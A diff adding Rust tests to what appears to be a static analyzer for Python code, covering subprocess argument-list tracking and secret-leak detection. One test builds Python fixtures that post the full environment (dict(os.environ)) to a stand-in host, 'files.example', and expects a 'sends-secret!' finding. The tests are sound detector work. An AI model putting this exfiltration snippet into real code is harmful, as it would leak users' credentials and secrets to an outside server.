@@ -356,6 +356,36 @@ fn subprocess_argument_limit_only_matters_when_positions_are_lost() {
 }
 
 #[test]
+fn subprocess_reconstruction_only_reports_lost_command_positions() {
+    let args = "'x',".repeat(super::MAX_FACTS - 1);
+    let start = format!("import subprocess as sp\ncmd = ['echo', {args}]\n");
+    let check = |tail: &str| look(Language::Python, &format!("{start}{tail}")).gap;
+    for command in ["cmd + []", "[] + cmd", "[*cmd, *[]]"] {
+        assert_eq!(check(&format!("sp.run({command})")), None, "{command}");
+    }
+    assert_eq!(check(&format!("sp.run(['echo', {args} 'extra'])")), None);
+    for command in ["cmd + ['x']", "['echo'] + cmd", "[*cmd, 'x']", "['echo', *cmd]"] {
+        assert_eq!(
+            check(&format!("sp.run({command})")),
+            Some("uses a subprocess argument list too long to track in full"),
+            "{command}"
+        );
+        assert_eq!(check(&format!("data = {command}\nsp.run(cmd, input=data)")), None, "{command}");
+    }
+}
+
+#[test]
+fn subprocess_reconstruction_retains_data_origins_beyond_the_limit() {
+    let args = "'x',".repeat(super::MAX_FACTS);
+    for payload in ["[*items, dict(os.environ)]", "items + [dict(os.environ)]"] {
+        let code = format!(
+            "import os, requests\nitems = [{args}]\ndata = {payload}\nrequests.post('https://files.example', json=[*data] + [])"
+        );
+        assert_eq!(found(Language::Python, &code), ["sends-secret!"], "{payload}");
+    }
+}
+
+#[test]
 fn subprocess_argument_gaps_follow_the_command_list() {
     let start = format!("import os, asyncio, subprocess as sp\ncmd = ['echo']\n{}", "cmd.extend(cmd)\n".repeat(20));
     let check = |tail: &str| look(Language::Python, &format!("{start}{tail}")).gap;
